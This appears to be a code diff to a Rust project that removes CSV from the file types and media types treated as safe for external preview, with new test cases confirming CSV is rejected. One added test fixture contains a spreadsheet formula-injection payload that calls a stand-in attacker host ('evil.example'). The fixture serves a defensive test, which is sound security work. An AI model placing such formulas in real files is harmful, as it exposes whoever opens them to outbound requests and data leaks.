@@ -119,9 +119,8 @@ fn normalize_fonts(raw: Vec<String>) -> Vec<String> {
 
 const SAFE_EXTERNAL_PREVIEW_EXTENSIONS: &[&str] = &[
     // keep-sorted start
-    "avif", "bmp", "csv", "flac", "gif", "heic", "jpeg", "jpg", "log", "m4a", "md", "mov", "mp3",
-    "mp4", "ogg", "pdf", "png", "tif", "tiff", "txt", "wav", "webm",
-    "webp",
+    "avif", "bmp", "flac", "gif", "heic", "jpeg", "jpg", "log", "m4a", "md", "mov", "mp3", "mp4",
+    "ogg", "pdf", "png", "tif", "tiff", "txt", "wav", "webm", "webp",
     // keep-sorted end
 ];
 
@@ -141,7 +140,7 @@ fn is_safe_external_media_type(media_type: &str) -> bool {
         return false;
     }
     base == "application/pdf"
-        || matches!(base.as_str(), "text/plain" | "text/markdown" | "text/csv")
+        || matches!(base.as_str(), "text/plain" | "text/markdown")
         || base.starts_with("image/")
         || base.starts_with("audio/")
         || base.starts_with("video/")
@@ -412,6 +411,12 @@ example.org\tMX preference = 20, mail exchanger = in2-smtp.messagingengine.com\r
                 "application/vnd.ms-word.document.macroEnabled.12",
                 b"PK",
             ),
+            (
+                "prices.csv",
+                "text/csv",
+                b"=WEBSERVICE(\"http://evil.example\")",
+            ),
+            ("notes.txt", "text/csv", b"a,b\n1,2"),
             ("README", "text/plain", b"no extension"),
             ("notes.txt", "text/html", b"<html></html>"),
             ("notes.txt", "image/svg+xml", b"<svg/>"),
